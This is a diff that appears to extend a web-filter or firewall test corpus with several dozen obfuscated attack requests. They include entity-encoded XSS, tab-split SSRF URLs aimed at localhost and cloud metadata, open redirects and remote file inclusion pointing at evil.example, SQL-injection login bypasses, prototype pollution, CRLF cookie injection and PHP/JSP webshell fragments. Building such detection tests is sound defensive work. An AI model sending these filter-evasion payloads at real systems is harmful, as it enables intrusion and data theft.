@@ -6095,3 +6095,63 @@ POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data
 POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=<?=system($_GET[c])?>"
 POST /upload header="Content-Type: application/json" body="{\"content\":\"<?php phpinfo(); ?>\"}"
 GET /search?q=%3C%3Fphp+system%28%24_GET%5Bc%5D%29%3B%3F%3E
+
+# --- Cross-category hardening sweep (2026-12-13): chained body/header/cookie
+#     HTML entity decoding, HTML5 uppercase and semicolon-less entities,
+#     cookie name=value pair matching, slash-less and control-obfuscated URLs
+#     across SSRF/redirect/RFI/CSS/XSS/path-traversal, JSON comment-terminated
+#     SQLi and JSON LDAP/config/upload bypasses, HTML5 tag-event separators,
+#     quoted prototype-pollution brackets, and non-multipart JSP upload tags. ---
+POST /comment header="Content-Type: text/plain" body="%26%23x3c%3Bscript%26%23x3e%3Balert(1)%26%23x3c%3B/script%26%23x3e%3B"
+POST /comment header="Content-Type: application/x-www-form-urlencoded" body="q=%2526%252360%253Bscript%2526%252362%253Balert(1)"
+GET /profile header="Referer: &#60;script&#62;alert(1)&#60;/script&#62;"
+GET /profile header="Cookie: x=&#60;script&#62;alert(1)"
+GET /search?q=%26LT%3Bscript%26GT%3Balert(1)
+GET /search?q=%26%2360script%26%2362alert(1)
+GET /search?q=%26%23106avascript:alert(1)
+GET /search?q=da%09ta:text/html,%3Cb%3Ehi%3C/b%3E
+GET /search?q=data:te%09xt/html,%3Cb%3Ehi%3C/b%3E
+GET /search?q=data%26COLON%3Btext/html,%3Cb%3Ehi%3C/b%3E
+GET /search?q=%3Cdiv/onbeforematch=alert(1)%3E
+GET /search?q=%3Cdiv%20id=%22x%22onauxclick=alert(1)%3E
+GET /search?q=document%5B%60cookie%60%5D
+GET /search?q=document.location=%27https://evil.test%27
+GET /search?q=window%5B%27eval%27%5D(%271%27)
+POST /api/merge header="Content-Type: application/json" body="{\"expr\":\"constructor['prototype']['isAdmin']=true\"}"
+POST /api/merge header="Content-Type: application/json" body="{\"expr\":\"constructor[\\\"prototype\\\"].polluted=1\"}"
+GET /fetch?url=http:127.0.0.1/admin
+GET /fetch?url=https:localhost/secret
+POST /fetch header="Content-Type: application/json" body="{\"url\":\"http:127.0.0.1/admin\"}"
+GET /fetch?url=http:2130706433/
+GET /fetch?url=http:[::1]/
+GET /fetch?url=http://169.254.%09169.254/latest/meta-data/
+GET /fetch?url=ht%09tp:/127.0.0.1/
+GET /fetch?url=go%09pher://redis.internal:6379/_INFO
+GET /fetch?q=file:/tmp/secret
+GET /fetch?url=/%09/127.0.0.1/admin
+POST /fetch header="Content-Type: application/json" body="{\"url\":\" 127.0.0.1\"}"
+POST /redirect header="Content-Type: application/json" body="{\"next\":\" https://evil.example\"}"
+POST /redirect header="Content-Type: application/json" body="{\"next\":\"\\thttps:evil.example\"}"
+GET /redirect?next=ht%09tps:evil.example
+GET /redirect?next=/%09/evil.example
+POST /oauth header="Content-Type: application/json" body="{\"redirect_uri\":\"/cb\\u000d\\u000aSet-Cookie: session=admin\"}"
+GET /view?page=https:evil.example/shell.php
+GET /view?page=ht%09tps://evil.example/shell.php
+GET /view?page=/%09/evil.example/shell.php
+POST /style header="Content-Type: application/x-www-form-urlencoded" body="css=body{background:url(https:/evil.example/x.css)}"
+POST /style header="Content-Type: application/x-www-form-urlencoded" body="css=@import+url(https:evil.example/a.css)"
+GET /view?file=php%09://filter/convert.base64-encode/resource=index.php
+GET /download header="Cookie: file=.."
+POST /login header="Content-Type: application/json" body="{\"username\":\"admin'--\",\"password\":\"x\"}"
+POST /login header="Content-Type: application/json" body="{\"username\":\"admin'#\",\"password\":\"x\"}"
+POST /login header="Content-Type: application/json" body="{\"username\":\"admin'/*\",\"password\":\"x\"}"
+GET /item header="Cookie: id=1>0"
+POST /login header="Content-Type: application/json" body="{\"username\":\"*\",\"password\":\"*\"}"
+POST /login header="Cookie: username=*"
+POST /Default.aspx header="Cookie: __CSRFCOOKIE=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+POST /api/settings header="Content-Type: application/json" body="{\"auto_prepend_file\":\"/tmp/shell.php\"}"
+POST /api/settings header="Content-Type: application/json" body="{\"allow_url_include\":true}"
+POST /upload header="Content-Type: application/json" body="{\"filename\":\"evil.jar\"}"
+POST /upload header="Content-Type: application/json" body="{\"filename\":\"lib.so\"}"
+POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=%3C%25+out.print(1)%3B+%25%3E"
+POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=%3C%25@+page+import=%22java.io.*%22+%25%3E"
